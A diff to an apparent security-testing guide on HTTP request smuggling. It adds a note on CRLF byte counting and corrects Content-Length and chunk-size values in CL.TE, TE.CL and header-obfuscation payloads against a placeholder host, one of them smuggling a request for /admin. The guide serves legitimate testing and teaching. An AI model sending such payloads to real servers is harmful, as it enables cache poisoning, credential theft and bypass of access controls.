@@ -35,6 +35,8 @@ These behaviors can lead to persistent desynchronization, cache poisoning, crede
 
 ### Black-Box Testing
 
+Lines in the HTTP/1.1 examples below end in CRLF (`\r\n`), and every `Content-Length` value and chunk size counts those two bytes. If you change a payload, recalculate the lengths, or the front end waits for bytes that never arrive and the request times out.
+
 #### CL.TE Desynchronization
 
 In a CL.TE scenario, the front end uses `Content-Length` to determine request size, while the back end honors `Transfer-Encoding`.
@@ -42,7 +44,7 @@ In a CL.TE scenario, the front end uses `Content-Length` to determine request si
 ```http
 POST / HTTP/1.1
 Host: vulnerable-website.com
-Content-Length: 35
+Content-Length: 30
 Transfer-Encoding: chunked
 
 0
@@ -67,7 +69,7 @@ Host: vulnerable-website.com
 Content-Length: 4
 Transfer-Encoding: chunked
 
-5c
+28
 GET /admin HTTP/1.1
 Content-Length: 0
 
@@ -93,7 +95,7 @@ Common techniques include:
 ```http
 POST / HTTP/1.1
 Host: vulnerable-website.com
-Content-Length: 44
+Content-Length: 32
 Transfer-Encoding:\tchunked
 Transfer-Encoding: identity
 
